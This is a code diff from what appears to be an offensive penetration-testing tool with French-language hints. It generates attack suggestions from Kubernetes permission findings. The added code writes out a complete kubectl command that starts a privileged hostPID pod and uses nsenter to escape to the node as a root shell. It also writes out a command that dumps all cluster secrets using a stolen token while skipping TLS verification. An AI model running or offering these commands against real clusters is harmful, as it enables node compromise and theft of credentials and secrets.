@@ -545,16 +545,21 @@ def _enum_quests(state: State, sig: dict) -> list[dict]:
                              "peut exécuter (scan rce) » pour voir où tu peux exécuter des commandes.",
                              tool="kubelet"))
         elif f.source == "k8s" and f.target == "cani":
-            q = _enum(f"k8s:cani:{_key(f.detail)}", "high", f.title,
-                      "Avec le droit de créer des pods, un pod privilégié avec hostPID te sort sur le nœud "
-                      "(nsenter dans son PID 1). Avec le droit de lire les secrets, ils sont à portée de "
-                      "kubectl get secret -o json.")
-            q.update({"local": True, "command": f"kubectl --server=https://{f.host}:6443 "
-                      "--insecure-skip-tls-verify=true --token=<JETON> run privesc --image=alpine "
-                      "--restart=Never -it --rm --overrides='{\"spec\":{\"hostPID\":true,\"containers\":"
-                      "[{\"name\":\"privesc\",\"image\":\"alpine\",\"stdin\":true,\"tty\":true,\"command\":"
-                      "[\"nsenter\",\"--target\",\"1\",\"--mount\",\"--uts\",\"--ipc\",\"--net\",\"--pid\","
-                      "\"--\",\"/bin/sh\"],\"securityContext\":{\"privileged\":true}}]}}'"})
+            q = _enum(f"k8s:cani:{_key(f.detail)}", "high", f.title, "")
+            kubectl = (f"kubectl --kubeconfig=/dev/null --server=https://{f.host}:6443 "
+                       "--insecure-skip-tls-verify=true --token='<JETON>'")
+            if "*.* : " in f.detail or "pods : " in f.detail:
+                q["why"] = ("Tu peux créer des pods : un pod privilégié avec hostPID te fait sortir sur le nœud "
+                            "(nsenter dans son PID 1).")
+                q.update({"local": True, "command": f"kubectl --server=https://{f.host}:6443 "
+                          "--insecure-skip-tls-verify=true --token=<JETON> run privesc --image=alpine "
+                          "--restart=Never -it --rm --overrides='{\"spec\":{\"hostPID\":true,\"containers\":"
+                          "[{\"name\":\"privesc\",\"image\":\"alpine\",\"stdin\":true,\"tty\":true,\"command\":"
+                          "[\"nsenter\",\"--target\",\"1\",\"--mount\",\"--uts\",\"--ipc\",\"--net\",\"--pid\","
+                          "\"--\",\"/bin/sh\"],\"securityContext\":{\"privileged\":true}}]}}'"})
+            else:
+                q["why"] = "Tu peux lire les secrets du cluster : mots de passe et jetons y sont en base64."
+                q.update({"local": True, "command": f"{kubectl} get secrets -A -o json"})
             out.append(q)
         elif f.source == "k8s" and f.target == "secrets":
             out.append(_enum(f"k8s:secrets:{_key(f.detail)}", "high", f.title,
